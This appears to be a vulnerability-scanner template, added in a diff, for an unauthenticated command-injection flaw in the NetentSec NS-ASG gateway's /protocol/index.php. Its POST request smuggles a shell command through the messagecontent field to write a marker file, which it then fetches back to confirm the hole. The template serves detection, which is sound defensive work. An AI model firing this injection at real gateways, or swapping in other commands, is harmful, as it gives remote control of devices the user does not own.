@@ -1,0 +1,64 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-nsasg-index-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: "/protocol/index.php"
+    Headers: "Content-Type: application/x-www-form-urlencoded"
+    PostData: "jsoncontent={\"protocolType\":\"getsysdatetime\",\"messagecontent\":\"1;echo ts7f3a9c2e8b1d4p6>tsconv9c2e8b.txt;\"}"
+    AdditionalParams: ''
+    Remark: "messagecontent 拼接进 shell，写入标记文件"
+    ExecuteCondition: ""
+  - Method: GET
+    Url: "/protocol/tsconv9c2e8b.txt"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "回取标记文件验证执行"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: |-
+      ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: 网康NS-ASG
+Lang:
+  - php
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 网康NS-ASG安全网关 index.php 远程命令执行漏洞
+    Description: |
+      网康 NS-ASG 安全网关 /protocol/index.php 的 messagecontent 值未过滤，拼接进系统命令执行。
+      判定依据：探测版仅执行 echo 写入固定标记文件并回取验证，两步命中才判定。
+      已知边界：写入目录不可写时不命中。
+    Solution: |
+      对 messagecontent 做严格过滤；限制 /protocol/ 的外部访问。
+  en:
+    Name: NetentSec NS-ASG index.php RCE
+    Description: |
+      The messagecontent value of /protocol/index.php is concatenated into OS commands. Detection: the probe only echoes a marker into a file and fetches it back; both steps must hit.
+      Known limits: read-only dirs block hits.
+    Solution: |
+      Sanitize messagecontent; restrict access to /protocol/.
